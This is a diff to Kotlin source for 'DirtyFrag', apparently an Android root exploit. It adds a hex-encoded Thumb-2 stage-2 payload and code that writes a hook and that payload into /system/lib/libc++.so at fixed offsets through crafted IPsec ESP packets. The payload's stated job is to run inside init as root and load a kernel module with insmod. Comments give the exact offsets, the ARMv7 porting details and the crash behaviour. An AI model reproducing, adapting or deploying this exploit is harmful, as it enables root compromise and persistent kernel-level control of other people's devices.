@@ -194,25 +194,76 @@ object DirtyFrag {
     // wide-character stream seek is the one nothing on this path calls.
     private const val LIBCXX = "/system/lib/libc++.so"
     private const val SENTRY_OFF = 0x432c0
-    private const val PAYLOAD_OFF = 0x430b8
 
-    fun hookLibcxx(ctx: Context): String {
-        val hook = byteArrayOf(0xff.toByte(), 0xf7.toByte(), 0xfa.toByte(), 0xbe.toByte())
-        val payload = hexToBytes(
-            "2de98f100f2005a100220023ac2700dfbde88f1010b5044600f0f8b844464849540000bf"
-        )
-        if (payload.size != 36) return "df-hook: payload is ${payload.size} bytes, expected 36"
+    // The probe: proves the hook itself works, changes nothing but a thread name.
+    // 36 bytes, landing at basic_istream<wchar_t>::seekg (vaddr 0x440b9 -> file
+    // 0x430b9; the payload starts one byte earlier, at 0x430b8).
+    private const val PROBE_PAYLOAD_OFF = 0x430b8
+    private val PROBE_HOOK = byteArrayOf(0xff.toByte(), 0xf7.toByte(), 0xfa.toByte(), 0xbe.toByte())
+    private const val PROBE_PAYLOAD_HEX =
+        "2de98f100f2005a100220023ac2700dfbde88f1010b5044600f0f8b844464849540000bf"
+
+    // The real stage-2 payload: 244 bytes of Thumb-2 that gates on
+    // uid==0 && tid==1, takes a /dev/df mutex, forks, and execs
+    // /vendor/bin/insmod with the ko as vendor_modprobe.
+    //
+    // This could not be copied from upstream: libcxx.S there is aarch64.  The
+    // three things that differ are the syscall table, clone()'s argument order
+    // (armv7 swaps tls and child_tid) and the fact that the displaced
+    // instructions are Thumb (`push {r4,lr}; mov r4,r0`).
+    //
+    // Landing site is ostream::operator<<(bool) (vaddr 0x44371 -> entry 0x44370,
+    // 312 bytes) rather than seekg's 220: the real payload does not fit in 220,
+    // and both sites are in the same file page as sentry, so hook and payload
+    // are evicted together.
+    //
+    // Built and verified by work/df32/build.sh (hook target, return branch, all
+    // six adr targets and the write() length are asserted mechanically).
+    private const val STAGE2_PAYLOAD_OFF = 0x43370
+    private val STAGE2_HOOK = byteArrayOf(0x00, 0xf0.toByte(), 0x56, 0xb8.toByte())
+    private const val STAGE2_PAYLOAD_HEX =
+        "9fb4c72700dfc8bbe02700df012835d16ff063001ca1c022c0f208020023a127" +
+        "7f0000df002829db11200021002200230024782700df002800d01fe06ff06300" +
+        "13a101220023a1277f0000df002812db0446204614a15ff01602042700df83b0" +
+        "17a000901ba001900020029014a0694600220b2700df0120f82700df9fbc10b5" +
+        "0446fff767bf00bf2f6465762f6466002f70726f632f73656c662f617474722f" +
+        "657865630000bf00753a723a76656e646f725f6d6f6470726f62653a73300000" +
+        "2f76656e646f722f62696e2f696e736d6f6400002f76656e646f722f6c69622f" +
+        "6c696262696e64657264656275672e736f0000bf"
+
+    fun hookLibcxx(ctx: Context): String = install(
+        ctx, "probe", SENTRY_OFF, PROBE_HOOK, PROBE_PAYLOAD_OFF, hexToBytes(PROBE_PAYLOAD_HEX)
+    )
+
+    /**
+     * Installs the real payload.  Only meaningful on a clean boot: the payload
+     * runs in init (uid 0, tid 1) and the only observable it leaves behind on a
+     * failure is /dev/df, which is also its re-entry mutex.
+     */
+    fun hookLibcxxStage2(ctx: Context): String = install(
+        ctx, "stage2", SENTRY_OFF, STAGE2_HOOK, STAGE2_PAYLOAD_OFF, hexToBytes(STAGE2_PAYLOAD_HEX)
+    )
+
+    private fun install(
+        ctx: Context, tag: String, hookOff: Int, hook: ByteArray, payloadOff: Int, payload: ByteArray
+    ): String {
+        // Regions are written 16 bytes at a time, so each one has to be a whole
+        // number of blocks; the tail is filled with whatever the file already
+        // holds instead of zeroes.
+        val hookRegion = hook + ByteArray(12)          // hook is 4 bytes, 4+12 = one block
+        val pad = (16 - payload.size % 16) % 16
+        val payloadRegion = payload + ByteArray(pad)
 
         val f = File(LIBCXX)
-        val oldA = ByteArray(16)
-        val oldB = ByteArray(48)
+        val oldHook = ByteArray(16)
+        val oldPayload = ByteArray(payloadRegion.size)
         runCatching {
-            RandomAccessFile(f, "r").use { it.seek(SENTRY_OFF.toLong()); it.readFully(oldA) }
-            RandomAccessFile(f, "r").use { it.seek(PAYLOAD_OFF.toLong()); it.readFully(oldB) }
-        }.onFailure { return "df-hook: cannot read $LIBCXX ($it)" }
+            RandomAccessFile(f, "r").use { it.seek(hookOff.toLong()); it.readFully(oldHook) }
+            RandomAccessFile(f, "r").use { it.seek(payloadOff.toLong()); it.readFully(oldPayload) }
+        }.onFailure { return "df-$tag: cannot read $LIBCXX ($it)" }
 
-        val regionA = hook + oldA.copyOfRange(4, 16)
-        val regionB = payload + oldB.copyOfRange(36, 48)
+        val regionHook = hookRegion.copyOfRange(0, 4) + oldHook.copyOfRange(4, 16)
+        val regionPayload = payload + oldPayload.copyOfRange(payload.size, payloadRegion.size)
 
         var encap: IpSecManager.UdpEncapsulationSocket? = null
         var spiObj: IpSecManager.SecurityParameterIndex? = null
@@ -240,7 +291,7 @@ object DirtyFrag {
             // during that window runs the old function with foreign arguments.
             // Measured 2026-11-05 18:13: system_server died with SIGSEGV at
             // 0xfffffff4 while the hook was going in ahead of the payload.
-            for ((base, region) in listOf(PAYLOAD_OFF to regionB, SENTRY_OFF to regionA)) {
+            for ((base, region) in listOf(payloadOff to regionPayload, hookOff to regionHook)) {
                 var i = 0
                 while (i < region.size) {
                     val want = region.copyOfRange(i, i + 16)
@@ -251,26 +302,26 @@ object DirtyFrag {
                     val rc = nativeSendEsp(
                         encap.port, spiObj.spi, senderPort, LIBCXX, base + i, seq++, iv
                     )
-                    if (rc != 0) return "df-hook: send at ${Integer.toHexString(base + i)} rc=$rc"
+                    if (rc != 0) return "df-$tag: send at ${Integer.toHexString(base + i)} rc=$rc"
                     sent++
                     i += 16
                 }
             }
             Thread.sleep(300)
 
-            val nowA = ByteArray(16)
-            val nowB = ByteArray(36)
-            RandomAccessFile(f, "r").use { it.seek(SENTRY_OFF.toLong()); it.readFully(nowA) }
-            RandomAccessFile(f, "r").use { it.seek(PAYLOAD_OFF.toLong()); it.readFully(nowB) }
-            val line = "df-hook sent=$sent sentry_ok=${nowA.contentEquals(regionA)} " +
-                "payload_ok=${nowB.contentEquals(payload)} hook=${hex(nowA.copyOfRange(0, 4))}"
+            val nowHook = ByteArray(16)
+            val nowPayload = ByteArray(payload.size)
+            RandomAccessFile(f, "r").use { it.seek(hookOff.toLong()); it.readFully(nowHook) }
+            RandomAccessFile(f, "r").use { it.seek(payloadOff.toLong()); it.readFully(nowPayload) }
+            val line = "df-$tag sent=$sent hook_ok=${nowHook.contentEquals(regionHook)} " +
+                "payload_ok=${nowPayload.contentEquals(payload)} hook=${hex(nowHook.copyOfRange(0, 4))}"
             Log.i(TAG, line)
             // A wrong patch kills init and panics the kernel within milliseconds,
             // taking logcat with it.  Persist the verdict first.
             runCatching { File(f.parentFile, "dfhook.log").writeText(line + "\n") }
             return line
         } catch (t: Throwable) {
-            val line = "df-hook failed: ${t.javaClass.simpleName}: ${t.message}"
+            val line = "df-$tag failed: ${t.javaClass.simpleName}: ${t.message}"
             Log.e(TAG, line, t)
             return line
         } finally {
